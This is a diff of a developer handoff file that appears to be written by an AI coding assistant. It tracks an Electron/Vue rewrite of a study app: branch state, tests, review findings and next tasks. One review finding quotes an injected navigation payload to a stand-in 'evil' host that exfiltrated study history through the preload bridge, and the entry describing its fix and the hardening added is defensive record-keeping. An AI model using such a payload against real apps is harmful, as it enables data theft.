@@ -1,6 +1,383 @@
-# Session Handoff — NerdyApp Companion (build iteration V3)
+# Session Handoff — NerdyApp Companion (build iteration **V3** — desktop stack changed 2026-07-27)
 
-> ## ⏩ LATEST (2026-07-26, "Phase 2 — the signal" session) — READ THIS FIRST
+> ## ⏩ LATEST (2026-07-29, "P31C-1 — the `ui` package, decision C1" session) — READ THIS FIRST
+>
+> **State:** on **`feat/p31c-1-ui-shell`**, clean, **not pushed and NOT merged**. Last commit
+> **`d89aa79`**, ten commits on top of `366b3c0`. The base branch `feat/v4-electron-rewrite` is
+> unchanged; `main` is still at `d70d6a8`, deliberately.
+> **264 tests (32 app + 188 core + 44 ui), up from 207.** `npm test`, `npm run typecheck` and
+> `npm run lint` all exit 0.
+>
+> **⚠️ THIS SLICE IS MID-FLIGHT: 8 of 19 tasks done.** The plan
+> (`docs/superpowers/plans/2026-07-28-p31c-ui-package.md`) is the task list and it is authoritative —
+> **resume at Task 9.** Everything below describes a branch that is half-built on purpose, not a
+> finished slice.
+>
+> ### ⚠️ NAMING CHANGED — Isaac, 2026-07-28, and it is binding
+>
+> **The `V3-x` slice scheme is retired. Use the plan id.** This slice is **P31C**; the next is
+> **P31D**. The deferred reactivity decision the previous handoff invented as **`V3-1` does not
+> exist** — it is **decision C1**, matching P31B's B2/B4/B6/B7. Merged commit subjects
+> (`slice V3-A`, `slice V3-B`) and the branch name `feat/v4-electron-rewrite` are published history
+> and are left alone. **Older blocks in this file still say V3-C / V3-D / V3-1; read those as
+> P31C / P31D / C1.**
+>
+> ### What shipped (tasks 1–8, all committed)
+>
+> `desktop/packages/ui` — a real workspace package holding every Vue component and the renderer's
+> read state. It imports Vue and `@nerdyapp/core` **types** only, and receives a `Gateway` that the
+> preload object satisfies structurally, so the same UI runs against SQLite, against the in-memory
+> fixtures, and in a component test without knowing which. Shipped: the Modernist theme with bundled
+> Archivo · `MockStamp` · the example-data module · `AppRoot` + the sidebar shell with a notice bar ·
+> **decision C1** · `core` validators for colour/source/sourceName/note · the allowlist **10 → 13** ·
+> the **Subjects view with full CRUD**. Spec: `docs/superpowers/specs/2026-07-28-p31c-ui-package-design.md`.
+>
+> **Decision C1 — reactivity, ANSWERED** (`packages/ui/src/data/{resource,store}.ts`). Five named
+> resources (`subjects`, `archivedSubjects`, `history`, `activeSession`, keyed `sessionDetail(id)`),
+> each individually invalidatable, driven by an invalidation map that is **data** and is tested per
+> mutation by counting the reads the gateway actually receives. **No new IPC shape**: every mutation
+> today is renderer-initiated, so a push channel would ship with no producer — Phase 3's focus-loss
+> writes are one call site into the same `invalidate()`, which is what makes this not a one-way door.
+> The generation counter is the load-bearing part; **both orderings are tested, and removing the
+> check breaks ONLY the mirror one.**
+>
+> **27 probes seen red**, every restore verified byte-identical.
+>
+> ### ⚠️ FIVE FINDINGS — none of these came from reading the code
+>
+> 1. **TWO OF MY TESTS COULD NOT FAIL.** "Start reports which subject" and "edit writes to the edited
+>    row" both stayed **green** against a `SubjectsView` deliberately rewired to always act on row
+>    zero. Cause: both subjects were created on the same fixed clock, so `created_at DESC, id DESC`
+>    fell through to a UUID tie-break and the target *sometimes was* row zero. Fixed by advancing the
+>    clock per subject, creating the target BEFORE the decoy, and making each test **assert its own
+>    precondition** (`expect(which).not.toBe(0)`). Same class as V3-B's "two events of the same kind,
+>    so the tie-break was invisible".
+> 2. **`.vue` files were never linted at all.** `eslint.config.js` scoped the type-aware block to
+>    `files: ['**/*.ts']`. Probed both ways: a floating promise inside `<script setup>` is reported
+>    with the new `vue-eslint-parser` block and silently ignored without it.
+> 3. **A measured binding divergence.** The same refusal arrives as a raw `ValidationError` (`.name`)
+>    from `core` but as an `IpcError` (`.kind`) after structured clone. Reading only `kind` would have
+>    made every test see `'Error'` while production saw `'ValidationError'` — a view branching on
+>    `kind` written against the wrong string. `describeError` reads both; a test asserts the two
+>    shapes produce identical output.
+> 4. **`subjects.update` validated only the name** (pre-existing), so validation a subject passed at
+>    creation could be undone by editing it. All four fields now validated in both bindings.
+> 5. **The colour guard caught a layering slip** — the marker palette inlined in `SubjectDialog.vue`.
+>    It moved to `theme/palette.ts`, the exemption widened from one file to the theme layer, and a
+>    **second guard covers `.ts`** so the wider exemption could not quietly become a hole.
+>
+> **The pattern to expect, now three-for-three:** every source-scanning guard in this repo fires on
+> its own documentation. `ui/src/index.ts`, `app/src/shared/ipc.ts` and `MockStamp.vue` each tripped a
+> guard by *describing* what the guard forbids. That is designed behaviour — comment-stripping was
+> tried in V3-A and failed **unsafely** — so the fix is always to reword the comment, never the guard.
+>
+> ### ⚠️ HONEST STATUS — what is NOT verified
+>
+> - **The Electron app has not been built or launched this session.** The renderer still mounts the
+>   old unstyled `App.vue`; the `ui` package is **not wired in** until Task 13. `App.vue` was patched
+>   to keep compiling against the widened allowlist and nothing more.
+> - **Neither smoke has been run since the allowlist widened (Task 5).** `npm run smoke` and
+>   `npm run smoke:test` are owed and are part of Task 14.
+> - **The font/CSP risk is unresolved and untested** (spec §8 risk 1, Task 13 step 3): the window
+>   loads via `loadFile`, so the origin is `file://` and `default-src 'self'` governs `font-src`.
+>   Whether Chromium admits a sibling `file://` font asset **must be checked in the built app with
+>   output seen** — the plan gives an ordered fallback ending in "drop to the system stack and record
+>   it as a deviation rather than claim the Modernist type".
+> - **9 high-severity npm advisories**, all dev-only transitives (`brace-expansion` under eslint's
+>   `minimatch`; `js-beautify` under `@vue/test-utils`). Nothing reaches the shipped bundle; the fix
+>   is a breaking eslint 10 upgrade, deliberately not done mid-slice.
+>
+> ### ▶ DO THIS NEXT — resume P31C-1 at **Task 9**
+>
+> Work the plan in order; it carries the real code for each step.
+> **Tasks 9–12** — `StatsView` (real history + the inline detail expansion, `forgetSessionDetail` on
+> collapse) · `TodayView` + `SettingsView` (real backup) · the three fully-stamped views
+> (Schedule/Goals/Library) · `FocusBar` (the 96px tabular timer, **elapsed from
+> `ActiveSession.restore(snapshot).elapsedMs(now)` — a clock, never a counter**, and a latched End).
+> **Task 13** — wire the renderer to `AppRoot`, delete `App.vue`, **and do the font/CSP check in the
+> built app**. **Task 14** — rewrite the smoke against the new DOM, then open PR-1 and **dispatch the
+> C1 review**.
+> Then **PR-2 (tasks 15–19)** on `feat/p31c-2-session-flow`: `saveSurvey` (allowlist 13 → 14) · the
+> interaction counter **and its probe, whose two zero-assertions are the whole point** · the survey
+> dialog · the mode prompt · the eight budget tests · the smoke extension and the budget review.
+> **Do not re-litigate** the seven carried-over invariants in V3 spec §4.
+>
+> **Next-session execution (chosen this handoff, 2026-07-29):**
+> - **Mode: Hybrid** — inline by default, with a dedicated independent review on **exactly two
+>   targets**: **decision C1** (before PR-1 merges) and **the survey interaction budget** (before PR-2
+>   merges). Isaac's standing choice, confirmed again. No per-role subagent model table applies.
+> - Hybrid has now caught a real defect in **six** consecutive slices; this session it found two tests
+>   that could not fail.
+> ---
+> ## ⏪ PREVIOUS (2026-07-27, "V3-B — Electron shell, IPC, two executables" session)
+>
+> **State:** on **`feat/v4-electron-rewrite`** (the integration branch), clean, in sync with
+> `origin`. Last commit **`faad665`** — PR #7 squash-merged, branch `feat/v3b-electron-shell`
+> deleted — on top of `aa8ac73`. **`main` is still at `d70d6a8`, deliberately.**
+> **207 tests (178 core + 29 app); CI green on both jobs.**
+>
+> **THE APP RUNS.** `nerdyapp.js` opens a window, creates a subject, runs a real session with
+> pause/resume, records a distraction, ends it, shows history, and the data survives a restart —
+> masterplan L3 satisfied. Unstyled: the Modernist theme and the six other views are V3-C's.
+>
+> **The gating question is answered: `node:sqlite` WORKS in Electron 43.2.0** (Node 24.18.0, SQLite
+> 3.53.1, no `--experimental-sqlite`). `better-sqlite3` is not needed and `driver.ts` never changed.
+> Ten capability checks live on as `npm run verify:sqlite`, in CI — the failure mode is **silent**,
+> since `core` would keep passing under plain Node while the shipped app could not open a database.
+>
+> **Shipped:** electron-vite + Vue 3 shell with `contextIsolation`/`sandbox` on and navigation
+> locked to its own document · a hand-enumerated **10-operation preload allowlist** pinned in three
+> places that must agree · `SessionController` as the single owner of live session state · the two
+> executables (`nerdyapp.js` real SQLite on a **fresh** database, `nerdyapp-test.js` in-memory
+> fixtures opening no file) · **one contract suite run against BOTH bindings** · backup via
+> `VACUUM INTO` · CI that builds both executables and runs both smoke flows.
+>
+> **29 probes seen red this slice.** The smoke drives the real UI in eleven steps and is itself
+> probed: removing the navigation hardening, or making the Distracted button silently record
+> nothing, each fails it.
+>
+> **⚠️ TWO INDEPENDENT REVIEWS FOUND FOUR CRITICALS. Read these — three are the kind that only
+> surface when someone inspects the artefact instead of the source.**
+> 1. **A VERIFIED EXPLOIT.** There was no `will-navigate` restriction, so one line of injected
+>    script (`location.href='http://evil/'`) carried the preload bridge to an attacker-controlled
+>    origin — where the meta CSP does **not** apply, because it died with the local document. The
+>    reviewer ran it inside the real built app and read the whole study history from a remote page.
+>    Closed with `will-navigate` + `setWindowOpenHandler` + `will-attach-webview` denial, a hardened
+>    CSP, and an `app.isPackaged` gate on `ELECTRON_RENDERER_URL`. **`window.open` was verified NOT
+>    to inherit the bridge** — the folklore answer would have missed the real vector.
+> 2. **`npm run smoke` wrote to the REAL database, and had already done so** — 11 junk subjects, 11
+>    sessions, 22 interruptions, with no UI to delete them. The smoke drives a *real* session and
+>    nothing pointed it elsewhere. **Every isolation guard in the slice inspected CODE; none asked
+>    which database the binary was aimed at.** Fixed with an explicit `--nerdy-data-dir` flag
+>    (named to avoid Electron's reserved `--user-data-dir`) and a throwaway directory per run. The
+>    polluted file was removed and left to recreate; the Flutter-era database was never touched.
+> 3. **A second instance closed the live session as `crashed`.** Recovery runs at open and cannot
+>    tell running from crashed, so double-clicking the icon mid-session ended it at its last pause
+>    watermark — and a crashed session can never be surveyed, so 90 minutes of study became
+>    permanently unratable while the first window kept ticking. `requestSingleInstanceLock` added.
+> 4. **A failed backup destroyed the previous good backup.** It deleted the target before vacuuming,
+>    so a full disk left the user with an error and *no* backup — in the one feature whose stated
+>    purpose is not losing data. Now vacuums to a sibling and renames over; the failure path had no
+>    test at all and has two now.
+>
+> **Fixture divergence, measured:** the fixture accepted an unknown `subjectId` and a duplicate
+> session id, and constraint refusals arrived as a bare `Error` from SQLite but `DomainStateError`
+> from the fixture — which crosses IPC as `kind`, so a renderer branch written while debugging on
+> the test build fell through silently in production. Errors are now translated at the data layer.
+>
+> **THREE OF MY TESTS COULD NOT FAIL.** Worst: *"main registers a handler for exactly the
+> allowlisted channels"* compared `CHANNELS` to a list derived from `CHANNELS`, so deleting a
+> handler left it green. Also: *"self reports are counted per session"* had one session in scope;
+> *"ordered by time then by id"* used two events of the same kind so the tie-break was invisible;
+> the immutability contract could not observe `updatePausedDuration` at all (`HistoryEntry` gained
+> `pausedDurationS` so it can); the privacy guard keyed on `Function.length`, which a rest-parameter
+> refactor defeats; and the paths nesting test stripped a literal backslash, making it vacuous off
+> Windows.
+>
+> **▶ DO THIS NEXT — V3-C: the `ui` package, the Modernist theme, and the seven views.**
+> 1. Port `app-flutter/lib/core/theme/modernist.dart` and the seven views from
+>    `app-flutter/lib/features/*/presentation/`. Tokens in V3 spec §4.7 and the design bundle.
+> 2. **Decision V3-1 — reactivity.** The renderer currently re-queries after every mutation. Design
+>    the real answer now that there are views to serve.
+> 3. The survey dialog and its ≤2-interaction budget, counted **mechanically** from real events.
+> 4. Widening the preload allowlist is deliberate: `saveSurvey` and the rest must be added to
+>    `shared/ipc.ts`, a main handler, the preload object AND the surface test together.
+> **Do not re-litigate** the seven carried-over invariants in V3 spec §4.
+>
+> **Next-session execution (chosen this handoff, 2026-07-27):**
+> - **Mode: Hybrid** — inline by default, with a **dedicated independent review pass on the risky
+>   pieces only**. Isaac's standing choice, confirmed again for V3-C. No per-role subagent model
+>   table applies.
+> - **V3-C's review targets** (name them when dispatching, don't review the whole slice):
+>   1. **The survey interaction budget.** Phase 2's exit criterion is ≤2 interactions for the common
+>      path and 1 to dismiss, counted **mechanically from real events** — the Flutter build proved
+>      `enterText` dispatches neither a pointer nor a key event, so a hand-counted or
+>      wrong-mechanism counter is worthless. This is the one V3-C deliverable with a numeric gate.
+>   2. **Decision V3-1, reactivity.** It touches every view at once, and getting it wrong is a
+>      rewrite rather than a fix.
+> - **Why not full subagent-driven:** V2 was abandoned partly over exactly that — ~4 agent
+>   round-trips per task meant a ten-task phase implied ~7 hours with little visible progress
+>   (masterplan §1a). Hybrid has caught a real defect in every slice it has run on, five for five.
+>
+> **⚠️ THE LESSON THIS SLICE ADDS, carried at the top of the gotchas: every guard in V3-B inspected
+> SOURCE, and the two worst findings — a live navigation exploit and a smoke run that had been
+> writing junk into the real database for hours — were invisible to all of them. Both needed
+> someone to run the built artefact and look at the file on disk. Ask what the thing DOES, not only
+> what the code says.**
+> ---
+> ## ⏪ PREVIOUS (2026-07-27, "V3-A — core in TypeScript" session)
+>
+> **State:** on **`feat/v4-electron-rewrite`** (the integration branch), clean, in sync with
+> `origin`. Last commit **`e402baa`** — PR #6 squash-merged, branch `feat/v3a-core-typescript`
+> deleted — on top of `b1a1d85`. **`main` is still at `d70d6a8`, deliberately:** it must not
+> receive a half-ported app, so V3-B/C/D land on this branch and it merges to `main` once the
+> rewrite is runnable. **107 tests green; CI green on both jobs (`build` + `desktop`).**
+>
+> **⚠️ Manual verification is NOT discharged by any of this.** The one-hour wall-clock accuracy
+> check and the crash-recovery kill test are properties of the *product* and are owed against a
+> real Electron build (V3-D). Nothing in V3-A touches them.
+>
+> **⚠️ NAMING CORRECTED THIS SESSION.** The previous session labelled the Electron rewrite "V4".
+> Isaac overturned that: the masterplan, the four design documents, the frozen schema v1 and the
+> whole phase sequence carry across untouched, and the stack-change spec itself calls the result
+> "a port of proven logic, not a redesign". A stack change inside a surviving plan is **not** a
+> from-scratch restart, so **this is still build iteration V3** and `CLAUDE.md`'s "Currently V3" is
+> now correct rather than stale. **Three numbers, deliberately distinct** (extends `CLAUDE.md`'s
+> two): build iteration **`V3`** · release version **`v0.*.*`** · plan id
+> **`P<iteration><plan><slice>`**, so this slice's plan is **P31A**. Rewrite slices are
+> **V3-A … V3-D**. The branch name `feat/v4-electron-rewrite` and the commit subjects of `b4cd16e`,
+> `a695f8d`, `b63d016`, `b1a1d85` still say V4 — published history, left alone; the branch dies at
+> merge.
+>
+> **V3-A — `core` in TypeScript: DONE & merged (PR #6).** Shipped: npm workspace under `desktop/`
+> (TS strict + `NodeNext`, vitest, ESLint type-checked with `no-floating-promises`); `SqliteDriver`
+> over `node:sqlite` with a SAVEPOINT-based `Database`; `schema.sql` applied verbatim on open;
+> `ensureLocalUser`; the `ActiveSession` timing state machine; all four repositories behind the
+> port interfaces of V3 spec §5; `loadSessionDetail`; the privacy write-confinement guard; a
+> second CI job on `windows-latest` with Node pinned `25.7.0`.
+>
+> **Nineteen guards probed RED before being trusted**, each asserting its edit actually applied and
+> each file verified byte-identical afterwards (outputs tabulated in PR #6). Notable: the schema
+> freeze replacement catches an added **table**, which the retired drift verifier at its defaults
+> (`validateDropped: false`) did not.
+>
+> **A defect found while writing the tests:** every repository method declared `Promise<void>` but
+> **threw synchronously** — sync bodies with a `Promise.resolve()` tail — so `Promise.all([...])`
+> or a bare `.catch()` would have got an uncaught exception instead of a rejection. Same
+> async-hazard family as the duplicate-pause bug. All four are genuinely `async` now, pinned by a
+> named test in two files.
+>
+> **The independent review pass found the privacy commitment was NOT actually enforced.** Five
+> bypasses were demonstrated *green* against a guard that had already been probed four times; all
+> five are now caught. In order of how likely they were to be hit by accident:
+> 1. **`kind` was a shape check, not a vocabulary.** `/^[a-z_]+$/` accepts `app_switch_chrome`,
+>    `discord`, `whatsapp` — nearly every app name slugs into it. The realistic failure was never
+>    malice: it is Phase 3's window watcher writing `` `app_switch_${slug(appName)}` ``, the most
+>    natural line of code someone will write, with every identity-shaped guard green. **`kind` is
+>    now a CLOSED SET** of the seven documented kinds.
+> 2. **Comment stripping hid real code from the scan** — a string containing `//` or `/*` erased a
+>    following `INSERT`. It failed *unsafely*. Stripping removed.
+> 3. **The reader exemption was an unconditional `continue`**, so the declared reader could INSERT.
+> 4. **The owner check was a one-word grep**, which a positional `INSERT INTO interruptions VALUES
+>    (?×11)` walks past — the 11th column IS the free-text one.
+> 5. **Only `<pkg>/src` was walked**, while Electron scaffolds put main/preload at
+>    `packages/app/electron/main.ts` — outside `src/`, and exactly where the window name lives.
+>
+> Also from the review: **`transaction()` silently lost atomicity for any async callback** (RELEASE
+> fires while the body is in flight, so a later throw never rolls back — and the Dart original is
+> literally `transaction(() async {…})`, so V3-B's natural port is the broken shape); **
+> `ActiveSession` immutability was not real** (`readonly` blocks reassigning a field, not mutating
+> the `Date` it points at); and a mutation harness found `elapsedMs` **sub-second precision was
+> asserted nowhere** — every assertion used whole minutes, while `elapsedMs` is what becomes
+> `actual_duration_s`. `schema.test.ts` now also asserts schema v1 declares **no triggers and no
+> views**: a trigger can write a table from inside the database, and a view lets a reader select
+> the data without ever naming it.
+>
+> **Two deliberate deviations from the Dart original, recorded not absorbed:** negative durations
+> clamp in `end()`/`resume()`/`totalPausedMs()` (Dart clamped only the crash path, so `logPause`
+> and the session writer disagreed about one pause); and a `Clock` is injected into every
+> repository, which makes the `updated_at` watermark assertable.
+>
+> **One CI failure, and the verification habit that caused it — the more durable lesson.** After
+> the review fixes, CI's `desktop` job failed while reporting **107 tests passed**: refusing an
+> async transaction callback abandoned a promise that then rejected with nothing listening, and
+> vitest exits non-zero on an unhandled rejection. It had already been failing locally. My check
+> was `npx vitest run … | grep -E "Tests "`, which hid the `Errors 1 error` line **and** replaced
+> vitest's exit code with grep's. Fixed by neutralising the orphan before throwing; re-verified by
+> capturing the real exit code at every step. **Never pipe a test run through a filter to decide
+> whether it passed.**
+>
+> **▶ DO THIS NEXT — V3-B: the Electron shell, IPC, and the two builds.**
+> 1. **Verify first whether Electron's bundled Node exposes `node:sqlite`.** Still unverified. If
+>    not, `better-sqlite3` is the fallback and **only `src/db/driver.ts` changes** — that is what
+>    the narrow driver interface bought.
+> 2. Main / preload / renderer; `nerdyapp.exe` binds SQLite on a **fresh** database,
+>    `nerdyapp-test.exe` binds in-memory fixtures and opens **no** database.
+> 3. `openDatabase({ schemaSql })` exists as the seam for getting `schema.sql` into a bundle —
+>    `core` has `noEmit` and reads it via `import.meta.url`, which a bundler will not carry.
+> 4. Port `backup.dart` (`VACUUM INTO`) once the save dialog exists.
+> **Do not re-litigate** the seven carried-over invariants in V3 spec §4.
+>
+> **Next-session execution:** **Hybrid** — inline by default, dedicated independent review on
+> correctness-critical work. It has now paid for itself four times; this session it caught a
+> privacy guarantee that was not actually holding, which four rounds of my own red-probing had
+> missed. **The lesson to carry: probing a guard red proves it catches the failure you thought of.
+> It says nothing about the failure you didn't.**
+> ---
+> ## ⏪ PREVIOUS (2026-07-27, "V3 pivot — Electron rewrite begins" session)
+>
+> **State:** branch **`feat/v4-electron-rewrite`** (pushed), one file uncommitted
+> (`docs/superpowers/specs/2026-07-27-v3-desktop-stack-change.md` — the fresh-database decision;
+> commit it first). Last commit `b63d016` on top of `a695f8d`, `b4cd16e`, `d70d6a8`. `main` is at
+> `d70d6a8` with **Phases 0–2 complete in Flutter and all five PRs merged**.
+>
+> **⚠️ THE BIG CHANGE: the desktop app is being rewritten in Electron + Vue 3 + TypeScript.** Isaac
+> decided this on 2026-07-27, superseding masterplan §3 **locked decision 1** (Flutter). Read
+> `docs/superpowers/specs/2026-07-27-v3-desktop-stack-change.md` before touching anything — it is the
+> governing document for this iteration and records the decisions, the layout, and what must be
+> carried across verbatim. Summary of his choices:
+> - **Stack:** a web stack chosen for an "advanced / premium-ish" feel; the concrete pick was
+>   delegated to me → **Electron + Vue 3 + TypeScript**. (Tauri is the better engineering answer on
+>   paper — 5 MB exe, direct Win32, and Tauri v2 does Android — but it puts **Rust** into an iteration
+>   already abandoned twice. Recorded as the migration target if size/native depth ever dominate.)
+> - **Two genuinely different executables:** `nerdyapp.exe` = the product, database-backed, with
+>   minimal well-handled errors ("stable release"); `nerdyapp-test.exe` = **no database at all**,
+>   runs on example data, verbose errors, for walking and debugging the UX without touching real
+>   study history. The seam: `core` exposes repository *interfaces*; the product binds SQLite, the
+>   test build binds in-memory fixtures. Same `ui` package either way.
+> - **Fresh database.** The Electron build does not open the existing Flutter-era `nerdyapp.db`
+>   (it holds 1 subject, 2 sessions — nothing worth migrating). The old file stays on disk
+>   untouched. *(Wording repaired after the V4→V3 relabel, which had left this sentence saying
+>   "V3 does not open the V3 file".)*
+> - **Flutter is retired, not deleted** → moved intact to **`app-flutter/`**, reference only. Its
+>   tests are the behavioural specification the port must reproduce.
+> - **Full rewrite in one pass** (Isaac chose this after the V1-failure risk was stated) and **the
+>   Modernist design persists**.
+>
+> **What actually shipped this session (4 commits, nothing merged to `main`):**
+> `b4cd16e` the V3 decision record + **`desktop/packages/core/src/db/schema.sql`** — frozen schema v1
+> transcribed **byte-faithfully from the live database** via `sqlite_master`, not re-derived, so it is
+> ground truth; `a695f8d` the `app/` → `app-flutter/` move with `.gitignore` paths followed;
+> `b63d016` CI repointed at `app-flutter` so the reference suite stays green during the port.
+> Directory skeleton created: `desktop/packages/{core,ui,app,lab}` (`lab` is now vestigial — the
+> second app is `test`, not a lab; rename or drop it).
+>
+> **Two findings worth keeping:**
+> 1. **Node 25 ships SQLite built in** (`node:sqlite`) and reads the existing `nerdyapp.db` fine — no
+>    native module, no MSVC step. **Unverified for Electron**: Electron bundles its own Node, so
+>    confirm `node:sqlite` exists in the target Electron version before relying on it; `better-sqlite3`
+>    is the fallback (VS 2022 with the C++ workload is installed).
+> 2. **Toolchain present:** Node v25.7.0, npm 11.10.1, git 2.52.0, VS Community 2022.
+>
+> **Verification correction (important, don't re-record it wrong):** "all tests pass" this session
+> meant the **automated** Flutter suite (81 green, run twice). The **manual** walkthroughs were NOT
+> run — proven by the live DB holding zero `session_surveys` and zero `interruptions` rows. The
+> obligation transfers to V3: the one-hour wall-clock accuracy check and the crash-recovery kill test
+> are properties of the *product* and must be earned again in Electron before claiming Phase 1/2
+> parity.
+>
+> **▶ DO THIS NEXT — port `core` first (Isaac's choice), before any UI.**
+> 1. Commit the pending spec edit; scaffold the npm workspace under `desktop/` (workspaces, TS strict,
+>    vitest).
+> 2. **Port the correctness-critical logic to TypeScript in `desktop/packages/core`:** the
+>    `ActiveSession` timing state machine (`app-flutter/lib/features/session/domain/active_session.dart`)
+>    and the four repositories (subjects, sessions, surveys, interruptions) against `schema.sql`, with
+>    a vitest suite mirroring `app-flutter/test/` — that suite is the spec, and it already encodes two
+>    bugs found the hard way (§4 of the V3 spec lists all seven invariants that must survive the port).
+> 3. Only then the Electron shell, the `ui` package, and the seven views.
+> **Do not re-litigate** the seven carried-over invariants in V3 spec §4 (schema, timer laws, post-end
+> immutability, one-row-per-pause with state cleared before the await, survey rules, the privacy line,
+> the Modernist design). They were designed, reviewed and verified; the port reproduces them.
+>
+> **Next-session execution (chosen this handoff):**
+> - **Mode: Hybrid** — inline by default, with a **dedicated independent review pass on the
+>   correctness-critical pieces only**: the timer state machine, the repositories, and the privacy
+>   guard. This is Isaac's standing preference and it has now paid for itself three times (the
+>   design pass and the post-implementation review each caught a real duplicate-row bug the tests
+>   missed; a third pass caught three assertions that could not fail).
+> - No per-role subagent model table needed for hybrid mode.
+> ---
+> ## ⏪ PREVIOUS (2026-07-26, "Phase 2 — the signal" session)
 >
 > **State:** `main`, clean, in sync with `origin`. Last commit `fb9da40` ("feat: phase 2 - the
 > signal (survey persistence + interruption log) (#5)", squash merge) on top of `3df3bad` (UI
@@ -22,12 +399,21 @@
 > of locked decision 5. Spec: `docs/superpowers/specs/2026-07-26-phase-2-signal-design.md` (§7a is
 > the review table). Plan: `docs/superpowers/plans/2026-07-26-phase-2-signal.md`.
 >
-> **✅ MANUAL VERIFICATION: RUN AND PASSED (Isaac, 2026-07-27).** Phase 2's survey/distraction/Stats
-> walkthrough, Phase 1's crash-recovery kill test, and the shell's seven-view UX walkthrough were all
-> executed at the keyboard and reported passing, alongside the automated suite (81 green, run twice).
-> **Phases 1 and 2 are therefore DONE, not merely merged.** One caveat to close when convenient: the
-> one-hour wall-clock accuracy check needs 60 minutes of real elapsed time, so confirm explicitly
-> whether that specific one was run end-to-end or folded in with the rest.
+> **⚠️ VERIFICATION STATUS — corrected 2026-07-27 after checking the database.** The **automated**
+> suite is verified: 81 tests green, run twice by Isaac at the keyboard. The **manual** walkthroughs
+> are NOT evidenced and remain owed: the live database holds only two sessions, both from the
+> 2026-07-26 shell testing, both `mode='plain'`, with **zero `session_surveys` and zero
+> `interruptions` rows** — so Phase 2's survey/distraction/Stats walkthrough did not run against it,
+> and no crash-recovery kill test happened on 07-27 either. An earlier revision of this block
+> recorded all three as passed on the strength of an ambiguous "all tests pass"; that was wrong and
+> is retracted here.
+>
+> **How much this still matters, given the V3 rewrite:** less than it did. The Flutter app is now
+> reference-only, so re-running a retired app's checklist buys little. What carries forward is the
+> **automated** suite as the behavioural specification the rewrite must reproduce — and the
+> obligation itself transfers: the one-hour wall-clock accuracy check and the crash-recovery kill
+> test are properties of the *product*, so they must be run against the Electron build before V3 can
+> claim Phase 1/2 parity.
 >
 > **Launch gotcha that cost a debugging round:** the Release exe is at
 > `app\build\windows\x64\runner\Release\nerdyapp.exe`, and **cmd.exe rejects a leading `&`**
@@ -288,10 +674,17 @@
 
 NerdyApp is a Windows-first, offline-first study companion that helps a learner hold attention on one
 thing, keep a study habit alive, and see the work they actually did. The device is the source of truth;
-there is no server, no auth and no sync before v1.0. `docs/masterplan.md` is the governing document for
-sequencing and locked decisions — it supersedes the README roadmap where they disagree. Phase 0/1
-content is being delivered as **slices** (re-sliced 2026-07-26 to honour L3): each merge is a usable
-app, with infrastructure hardening following in thin slices.
+there is no server, no auth and no sync before v1.0. `docs/masterplan.md` remains the governing document
+for **sequencing and product decisions** — it supersedes the README roadmap where they disagree — with
+one exception: its §3 **locked decision 1 (Flutter) is superseded** by
+`docs/superpowers/specs/2026-07-27-v3-desktop-stack-change.md`, which is governing for **stack and
+architecture**. Each merge should still leave a usable app (L3).
+
+**Iteration status:** still build iteration **V3**. Phases 0–2 were completed in Flutter and are
+being **re-implemented** in Electron + Vue 3 + TypeScript. The phase *sequence and specs below are
+unchanged* — what changed is the client technology, which is a stack change inside a surviving plan,
+not a from-scratch restart (see the stack-change spec's preamble). Phases 0–2 are therefore
+"designed and proven, awaiting port", not "to design".
 
 Phases (from `docs/masterplan.md` §7, as re-sliced):
 
@@ -303,6 +696,11 @@ Phases (from `docs/masterplan.md` §7, as re-sliced):
   immutability tests, wall-clock accuracy (code merged; manual exit checks a+b still owed)
 - **Phase 2 — The signal** — **CODE DONE** (`fb9da40`) — survey persistence + interruption log
   (manual verification still owed before the phase is declared done)
+- **V3 pivot — Electron rewrite** — **IN PROGRESS** (branch `feat/v4-electron-rewrite`) — stack change
+  recorded, schema ported, Flutter retired to `app-flutter/`. **Phases 0–2 must be re-implemented in
+  the new stack before Phase 3 starts.** Rewrite slices: **P31A** (core, merged) → **P31B** (shell,
+  merged) → **P31C** (ui package + views + survey, **in progress, 8/19 tasks**) → **P31D** (parity
+  verification). *(The `V3-A…D` slice names are retired — see the naming note in the LATEST block.)*
 - **Phase 3 — Focused mode (Tier 1)** — TODO — fullscreen sessions, escapes detected and logged
 - **Phase 4 — Topics & mastery** — TODO
 - **Phase 5 — Consistency & insight** — TODO — strict streak, heatmap, analytics
@@ -312,6 +710,12 @@ Phases (from `docs/masterplan.md` §7, as re-sliced):
 - **Phase 9 — Finish** — TODO — installer, polish, `v1.0.0`
 
 ## ✅ Completed
+
+- **P31C-1 — the `ui` package (tasks 1–8 of 19)** (`9207f20`…`d89aa79`, 2026-07-29, **UNMERGED** on
+  `feat/p31c-1-ui-shell`) — full write-up in the LATEST block. The `ui` workspace package, Modernist
+  theme + bundled Archivo, `MockStamp` + example data, `AppRoot` + shell, **decision C1**, `core`
+  field validators, allowlist 10 → 13, Subjects with full CRUD. 264 tests; 27 probes red; two tests
+  found that could not fail. **The app is not yet wired to it and has not been launched.**
 
 - **Phase 2 — the signal** (`fb9da40`, 2026-07-26) — full write-up in the LATEST block. Survey
   persistence with a normally-ended guard, interruption log whose API cannot express app identity,
@@ -329,30 +733,111 @@ Phases (from `docs/masterplan.md` §7, as re-sliced):
 - **V3 bootstrap** (`a60a867`, `ae37ff5`, 2026-07-25) — new repo, docs carried across, post-mortems
   written, environment facts recorded in masterplan §1a.
 
+- **V3-B — Electron shell, IPC, two executables** (PR #7 → `faad665`, 2026-07-27, merged into
+  `feat/v4-electron-rewrite`, **not on `main`**) — full write-up in the LATEST block. The app runs:
+  a real session, persisted, surviving a restart. `node:sqlite` confirmed working in Electron.
+  207 tests; 29 probes red; two reviews that found a live exploit, a polluted real database, a
+  session-killing second instance, and a backup that destroyed its predecessor.
+
+- **V3-B — Electron shell, IPC, two executables** (PR #7 → `faad665`, 2026-07-27, merged into
+  `feat/v4-electron-rewrite`, **not on `main`**) — full write-up in the LATEST block. The app runs:
+  a real session, persisted, surviving a restart. `node:sqlite` confirmed working in Electron
+  43.2.0. A 10-operation preload allowlist, two executables, and one contract suite run against
+  both bindings. 207 tests; 29 probes red; two reviews that found a live exploit, a polluted real
+  database, a session-killing second instance, and a backup that destroyed its predecessor.
+
+- **V3-A — `core` in TypeScript** (PR #6, 2026-07-27, merged into `feat/v4-electron-rewrite`, **not
+  on `main`**) — full write-up in the LATEST block. npm workspace, `SqliteDriver` over
+  `node:sqlite`, `ActiveSession`, four repositories behind port interfaces, privacy guard, CI.
+  107 tests; 19 guards probed red; three-reviewer independent pass that found five live privacy
+  bypasses, a silent transaction-atomicity hole, and immutability that was not real.
